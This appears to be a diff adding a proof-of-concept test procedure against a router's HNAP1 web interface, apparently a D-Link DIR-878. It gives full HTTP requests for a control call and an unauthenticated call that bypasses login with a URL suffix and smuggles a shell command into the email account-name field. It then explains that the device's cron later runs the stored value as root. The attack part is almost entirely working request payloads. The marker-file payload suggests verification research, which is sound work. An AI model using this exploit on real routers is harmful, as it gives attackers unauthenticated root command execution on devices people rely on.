@@ -1,0 +1,22 @@
+
+[Step 1] Control: same action without the bypass suffix. Expect HTTP 401 and no state written.
+
+POST /HNAP1/ HTTP/1.1
+Host: {{target}}
+Content-Type: text/xml; charset=utf-8
+SOAPAction: "http://purenetworks.com/HNAP1/SetSysEmailSettings"
+Content-Length: 567
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><SetSysEmailSettings xmlns="http://purenetworks.com/HNAP1/"><SysEmail>true</SysEmail><EmailFrom>a@b.co</EmailFrom><EmailTo>a@b.co</EmailTo><SMTPServerAddress>smtp.test.com</SMTPServerAddress><SMTPServerPort>25</SMTPServerPort><Authentication>true</Authentication><AccountName>router-mail</AccountName><AccountPassword>AAAA</AccountPassword><OnLogFull>false</OnLogFull><OnSchedule>false</OnSchedule></SetSysEmailSettings></soap:Body></soap:Envelope>
+
+[Step 2] State establishment: unauthenticated, account name carries the payload. Expect HTTP 200 with SetSysEmailSettingsResult ERROR, while SysLogMail_Auth_Name is already stored.
+
+POST /HNAP1/?GetCAPTCHAsetting HTTP/1.1
+Host: {{target}}
+Content-Type: text/xml; charset=utf-8
+SOAPAction: "http://purenetworks.com/HNAP1/SetSysEmailSettings"
+Content-Length: 581
+
+<?xml version="1.0" encoding="utf-8"?><soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><SetSysEmailSettings xmlns="http://purenetworks.com/HNAP1/"><SysEmail>true</SysEmail><EmailFrom>a@b.co</EmailFrom><EmailTo>a@b.co</EmailTo><SMTPServerAddress>smtp.test.com</SMTPServerAddress><SMTPServerPort>25</SMTPServerPort><Authentication>true</Authentication><AccountName>x;id>/tmp/dir878_marker;#</AccountName><AccountPassword>AAAA</AccountPassword><OnLogFull>false</OnLogFull><OnSchedule>false</OnSchedule></SetSysEmailSettings></soap:Body></soap:Envelope>
+
+[Step 3] Device-side event, not an HTTP request: the router brings the WAN up (rc sets wan_wan0_status=CONNECTED) and its cron then runs /tmp/schedule/schedule_event syslog_event_start, which reaches rc start_SysLogMail and executes the stored value as root. /tmp/dir878_marker appears owned by root.
